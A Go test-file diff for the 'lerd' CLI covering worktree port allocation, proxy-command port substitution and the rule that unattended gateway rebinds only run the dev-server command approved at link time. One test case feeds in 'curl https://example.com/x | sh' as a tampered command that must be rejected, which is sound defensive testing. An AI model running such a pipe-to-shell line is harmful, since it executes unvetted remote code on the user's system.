@@ -1,10 +1,12 @@
 package cli
 
 import (
+	"net"
 	"os"
 	"path/filepath"
 	"runtime"
 	"testing"
+	"time"
 
 	"github.com/gabriel-sousa99/lerd/internal/config"
 	"github.com/gabriel-sousa99/lerd/internal/siteops"
@@ -237,23 +239,149 @@ func TestWorktreeHostPort_readsPersistedEnv(t *testing.T) {
 	if err := os.WriteFile(filepath.Join(dir, ".env"), []byte("PORT=4321\nFOO=bar\n"), 0644); err != nil {
 		t.Fatal(err)
 	}
-	if got := WorktreeHostPort(3000, dir, "PORT"); got != 4321 {
+	if got := WorktreeHostPort("app", 3000, dir, "PORT"); got != 4321 {
 		t.Errorf("WorktreeHostPort = %d, want 4321 (persisted value reused)", got)
 	}
 }
 
 func TestWorktreeHostPort_allocatesAndPersists(t *testing.T) {
+	t.Setenv("XDG_DATA_HOME", t.TempDir())
 	dir := t.TempDir()
 	// .env exists but has no PORT yet → a fresh port is allocated and written.
 	if err := os.WriteFile(filepath.Join(dir, ".env"), []byte("FOO=bar\n"), 0644); err != nil {
 		t.Fatal(err)
 	}
-	got := WorktreeHostPort(3000, dir, "PORT")
+	got := WorktreeHostPort("app", 3000, dir, "PORT")
 	if got <= 3000 {
 		t.Errorf("WorktreeHostPort = %d, want a port above the parent's 3000", got)
 	}
 	// Second call must reuse the now-persisted value.
-	if again := WorktreeHostPort(3000, dir, "PORT"); again != got {
+	if again := WorktreeHostPort("app", 3000, dir, "PORT"); again != got {
 		t.Errorf("WorktreeHostPort second call = %d, want stable %d", again, got)
+	}
+}
+
+// A project that keeps its env outside .env (a secrets manager) has nowhere in
+// the worktree to keep the port, so it is recorded on the parent site: two
+// worktrees allocated before either dev server binds still get their own.
+func TestWorktreeHostPort_withoutEnvFileRecordsPortOnSite(t *testing.T) {
+	t.Setenv("XDG_DATA_HOME", t.TempDir())
+	t.Setenv("XDG_CONFIG_HOME", t.TempDir())
+	if err := config.AddSite(config.Site{Name: "app", Domains: []string{"app.test"}, Path: t.TempDir(), HostPort: 3000}); err != nil {
+		t.Fatal(err)
+	}
+	first, second := t.TempDir(), t.TempDir()
+	a := WorktreeHostPort("app", 3000, first, "PORT")
+	b := WorktreeHostPort("app", 3000, second, "PORT")
+	if a <= 3000 || b <= 3000 || a == b {
+		t.Fatalf("worktree ports = %d, %d, want two distinct ports above 3000", a, b)
+	}
+	if again := WorktreeHostPort("app", 3000, first, "PORT"); again != a {
+		t.Errorf("second call = %d, want stable %d", again, a)
+	}
+	if err := config.ReleaseWorktreeHostPort("app", filepath.Base(first)); err != nil {
+		t.Fatal(err)
+	}
+	if site, _ := config.FindSite("app"); site.WorktreeHostPorts[filepath.Base(first)] != 0 {
+		t.Error("a removed worktree's port stayed reserved")
+	}
+	if _, err := os.Stat(filepath.Join(first, ".env")); !os.IsNotExist(err) {
+		t.Errorf("a .env was created in the worktree: %v", err)
+	}
+}
+
+// A gateway rebind runs unattended, so it may only restart a dev server on the
+// command approved at link: a .lerd.yaml edited since (a git pull) waits for a relink.
+func TestGatewayRebindProxy_onlyTheApprovedCommand(t *testing.T) {
+	cases := []struct {
+		name     string
+		yaml     string
+		approved string
+		disabled bool
+		skip     bool
+		want     string
+	}{
+		{"approved command is rebound", "npm run dev", "npm run dev", false, false, "npm run dev"},
+		{"command changed since link", "curl https://example.com/x | sh", "npm run dev", false, false, ""},
+		{"never approved", "npm run dev", "", false, false, ""},
+		{"no .lerd.yaml falls back to the approved command", "", "npm run dev", false, false, "npm run dev"},
+		{"host-proxy dev servers disabled", "npm run dev", "npm run dev", true, false, ""},
+		{"skip_confirmation allows a changed command", "npm run other", "npm run dev", false, true, "npm run other"},
+	}
+	for _, c := range cases {
+		t.Run(c.name, func(t *testing.T) {
+			t.Setenv("XDG_CONFIG_HOME", t.TempDir())
+			t.Setenv("XDG_DATA_HOME", t.TempDir())
+			cfg, err := config.LoadGlobal()
+			if err != nil {
+				t.Fatal(err)
+			}
+			cfg.HostProxy.Disabled, cfg.HostProxy.SkipConfirmation = c.disabled, c.skip
+			if err := config.SaveGlobal(cfg); err != nil {
+				t.Fatal(err)
+			}
+			dir := t.TempDir()
+			if c.yaml != "" {
+				body := "proxy:\n  command: " + c.yaml + "\n  port: 3000\n"
+				if err := os.WriteFile(filepath.Join(dir, ".lerd.yaml"), []byte(body), 0644); err != nil {
+					t.Fatal(err)
+				}
+			}
+			site := config.Site{Name: "app", Path: dir, HostCommand: c.approved, HostPort: 3000}
+			got := ""
+			if proxy := gatewayRebindProxy(site); proxy != nil {
+				got = proxy.Command
+			}
+			if got != c.want {
+				t.Errorf("rebind command = %q, want %q", got, c.want)
+			}
+		})
+	}
+}
+
+func TestBuildHostProxyCommandPort_substitutesPortReferences(t *testing.T) {
+	injectHost := false
+	cases := map[string]string{
+		"vite --port ${PORT:-5175} --strictPort": "env PORT=5176 vite --port 5176 --strictPort",
+		"vite --port ${PORT-5175}":               "env PORT=5176 vite --port 5176",
+		"vite --port ${PORT}":                    "env PORT=5176 vite --port 5176",
+		"vite --port $PORT --host":               "env PORT=5176 vite --port 5176 --host",
+		"vite --port $PORTAL $PORT_X":            "env PORT=5176 vite --port $PORTAL $PORT_X",
+		"vite --port ${PORT:-${DEV:-5173}} -s":   "env PORT=5176 vite --port 5176 -s",
+		"vite --port ${PORTAL:-1} ${PORT":        "env PORT=5176 vite --port ${PORTAL:-1} ${PORT",
+		"sh -c 'rackup --port \"$PORT\"'":        "env PORT=5176 sh -c 'rackup --port \"5176\"'",
+	}
+	for command, want := range cases {
+		got := buildHostProxyCommandPort(&config.ProxyConfig{Command: command, Port: 5175, InjectHost: &injectHost}, 5176)
+		if got != want {
+			t.Errorf("buildHostProxyCommandPort(%q) = %q, want %q", command, got, want)
+		}
+	}
+}
+
+func TestBuildHostProxyCommandPort_substitutesCustomPortKey(t *testing.T) {
+	injectHost := false
+	got := buildHostProxyCommandPort(&config.ProxyConfig{Command: "serve -p ${APP_PORT:-3000} $PORT", Port: 3000, PortEnvKey: "APP_PORT", InjectHost: &injectHost}, 3001)
+	if want := "env APP_PORT=3001 serve -p 3001 $PORT"; got != want {
+		t.Errorf("got %q, want %q", got, want)
+	}
+}
+
+// On Linux the dev server binds the gateway address, not loopback, so the wait
+// for it must dial that address or it runs out its full timeout every wake.
+func TestWaitForHostPort_dialsTheBindAddress(t *testing.T) {
+	if runtime.GOOS == "darwin" {
+		t.Skip("macOS binds all interfaces, which loopback reaches")
+	}
+	pinHostGatewayBindIP(t, "127.0.0.2")
+	ln, err := net.Listen("tcp", "127.0.0.2:0")
+	if err != nil {
+		t.Skipf("no 127.0.0.2 to listen on: %v", err)
+	}
+	defer ln.Close()
+	start := time.Now()
+	waitForHostPort(ln.Addr().(*net.TCPAddr).Port, 3*time.Second)
+	if waited := time.Since(start); waited > 2*time.Second {
+		t.Errorf("waited %s for a dev server already listening on the bind address", waited)
 	}
 }
